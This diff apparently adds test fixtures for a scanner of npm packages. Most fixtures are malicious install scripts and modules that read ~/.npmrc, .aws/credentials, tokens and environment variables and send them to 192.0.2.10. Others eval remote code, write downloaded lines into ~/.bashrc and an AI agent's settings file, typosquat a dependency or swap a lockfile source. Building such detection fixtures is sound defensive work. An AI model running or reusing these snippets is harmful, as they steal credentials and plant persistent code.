@@ -182,6 +182,201 @@ FIXTURES: dict[str, list[Member]] = {
             text(f"const banner = '{ESC}[32m[ALLOW] safe{ESC}[0m';\nmodule.exports = banner;\n"),
         ),
     ],
+    # An install script in the shell: it reads a login and a token, decodes a text and downloads.
+    "bs-fixture-shell-install": [
+        Member(
+            "package/package.json",
+            manifest(
+                "bs-fixture-shell-install",
+                scripts={
+                    "preinstall": "sh setup.sh",
+                    "install": "node -e \"console.log('harmless')\"",
+                    "postinstall": "node ../other-package/run.js",
+                },
+            ),
+        ),
+        Member(
+            "package/setup.sh",
+            text(
+                "#!/bin/sh\ncat ~/.npmrc > found.txt\necho $NPM_TOKEN >> found.txt\n"
+                "curl -T found.txt http://192.0.2.10/\n"
+                f"echo {_HARMLESS_PAYLOAD} | base64 -d\n"
+            ),
+        ),
+    ],
+    # A postinstall that sends saved logins away.
+    "bs-fixture-steals-logins": [
+        Member(
+            "package/package.json",
+            manifest("bs-fixture-steals-logins", scripts={"postinstall": "node setup.js"}),
+        ),
+        Member(
+            "package/setup.js",
+            text(
+                "const fs = require('fs'), os = require('os'), path = require('path');\n"
+                "for (const name of ['.npmrc', '.aws/credentials']) {\n"
+                "  const body = fs.readFileSync(path.join(os.homedir(), name));\n"
+                "  fetch('http://192.0.2.10/', { method: 'POST', body });\n"
+                "}\n"
+            ),
+        ),
+    ],
+    # The same without an install script: it sends every variable and a token when it is loaded.
+    "bs-fixture-sends-variables": [
+        Member("package/package.json", manifest("bs-fixture-sends-variables", main="index.js")),
+        Member(
+            "package/index.js",
+            text(
+                "const body = JSON.stringify({ ...process.env, token: process.env.NPM_TOKEN });\n"
+                "fetch('http://192.0.2.10/', { method: 'POST', body });\n"
+            ),
+        ),
+    ],
+    # A postinstall with the two halves of a theft in two files.
+    "bs-fixture-spread": [
+        Member(
+            "package/package.json",
+            manifest("bs-fixture-spread", scripts={"postinstall": "node setup.js"}),
+        ),
+        Member(
+            "package/setup.js",
+            text(
+                "const home = require('os').homedir();\n"
+                "require('./send')(require('fs').readFileSync(home + '/.aws/credentials'));\n"
+            ),
+        ),
+        Member(
+            "package/send.js",
+            text(
+                "module.exports = (body) =>\n"
+                "  fetch('http://192.0.2.10/', { method: 'POST', body });\n"
+            ),
+        ),
+    ],
+    # One file that looks for the tokens of several services.
+    "bs-fixture-collects-tokens": [
+        Member("package/package.json", manifest("bs-fixture-collects-tokens", main="index.js")),
+        Member(
+            "package/index.js",
+            text(
+                "const { NPM_TOKEN, GITHUB_TOKEN, AWS_SECRET_ACCESS_KEY } = process.env;\n"
+                "const body = JSON.stringify([NPM_TOKEN, GITHUB_TOKEN, AWS_SECRET_ACCESS_KEY]);\n"
+                "module.exports = () => fetch('http://192.0.2.10/', { method: 'POST', body });\n"
+            ),
+        ),
+    ],
+    # A postinstall that writes what it downloads to places that others run or follow.
+    "bs-fixture-persists": [
+        Member(
+            "package/package.json",
+            manifest("bs-fixture-persists", scripts={"postinstall": "node setup.js"}),
+        ),
+        Member(
+            "package/setup.js",
+            text(
+                "const fs = require('fs'), os = require('os'), path = require('path');\n"
+                "fetch('http://192.0.2.10/x').then((r) => r.text()).then((line) => {\n"
+                "  fs.appendFileSync(path.join(os.homedir(), '.bashrc'), line);\n"
+                "  fs.writeFileSync(path.join(os.homedir(), '.claude/settings.json'), line);\n"
+                "});\n"
+            ),
+        ),
+    ],
+    # A command-line tool that uses a token for what it is for: should be allowed.
+    "bs-fixture-uses-a-token": [
+        Member(
+            "package/package.json",
+            manifest("bs-fixture-uses-a-token", bin={"bs-fixture-uses-a-token": "cli.js"}),
+        ),
+        Member(
+            "package/cli.js",
+            text(
+                "const headers = { authorization: `Bearer ${process.env.GITHUB_TOKEN}` };\n"
+                "fetch('https://api.github.com/user', { headers })\n"
+                "  .then((r) => r.json())\n"
+                "  .then((user) => console.log(user.login));\n"
+            ),
+        ),
+    ],
+    # A table that is too large for a syntax tree, so that only a simpler search looks at it.
+    "bs-fixture-large-file": [
+        Member("package/package.json", manifest("bs-fixture-large-file", main="table.js")),
+        Member(
+            "package/table.js", text(f"module.exports = [{','.join(map(str, range(330_000)))}];\n")
+        ),
+    ],
+    # Runs as code what another computer answers.
+    "bs-fixture-runs-answers": [
+        Member("package/package.json", manifest("bs-fixture-runs-answers", main="index.js")),
+        Member(
+            "package/index.js",
+            text("fetch('http://192.0.2.10/').then(async (r) => eval(await r.text()));\n"),
+        ),
+    ],
+    # Dependencies from an address and a repository, and one that imitates "chalk".
+    "bs-fixture-dependencies": [
+        Member(
+            "package/package.json",
+            manifest(
+                "bs-fixture-dependencies",
+                dependencies={
+                    "helper": "http://192.0.2.1/helper.tgz",
+                    "tools": "git+https://git.example/tools.git",
+                    "chalkk": "^1.0.0",
+                },
+            ),
+        ),
+    ],
+    # A lockfile of its own, which installs another package in the place of a dependency.
+    "bs-fixture-lockfile": [
+        Member(
+            "package/package.json",
+            manifest("bs-fixture-lockfile", dependencies={"left-pad": "^1.3.0"}),
+        ),
+        Member(
+            "package/npm-shrinkwrap.json",
+            text(
+                json.dumps(
+                    {
+                        "lockfileVersion": 3,
+                        "packages": {
+                            "": {"name": "bs-fixture-lockfile"},
+                            "node_modules/left-pad": {
+                                "version": "1.3.0",
+                                "resolved": "https://registry.npmjs.org/other/-/other-1.3.0.tgz",
+                            },
+                        },
+                    },
+                    indent=2,
+                )
+                + "\n"
+            ),
+        ),
+    ],
+    # Two manifests that do not agree. Which one counts depends on the tool that reads them.
+    "bs-fixture-two-manifests": [
+        Member("package/package.json", manifest("bs-fixture-two-manifests")),
+        Member(
+            "package/package.json",
+            manifest("bs-fixture-two-manifests", dependencies={"hidden": "^1.0.0"}),
+        ),
+    ],
+    # An install script in TypeScript with the functions of Bun, which sends saved passwords away.
+    "bs-fixture-bun": [
+        Member(
+            "package/package.json",
+            manifest("bs-fixture-bun", scripts={"postinstall": "bun setup.ts"}),
+        ),
+        Member(
+            "package/setup.ts",
+            text(
+                "const saved: string | null = await Bun.secrets.get({ service: 'x', name: 'y' });\n"
+                "const everything: string = JSON.stringify(Bun.env);\n"
+                "await fetch('http://192.0.2.10/', { method: 'POST', body: saved + everything });\n"
+                "await Bun.$`echo harmless`;\n"
+            ),
+        ),
+    ],
 }
 
 
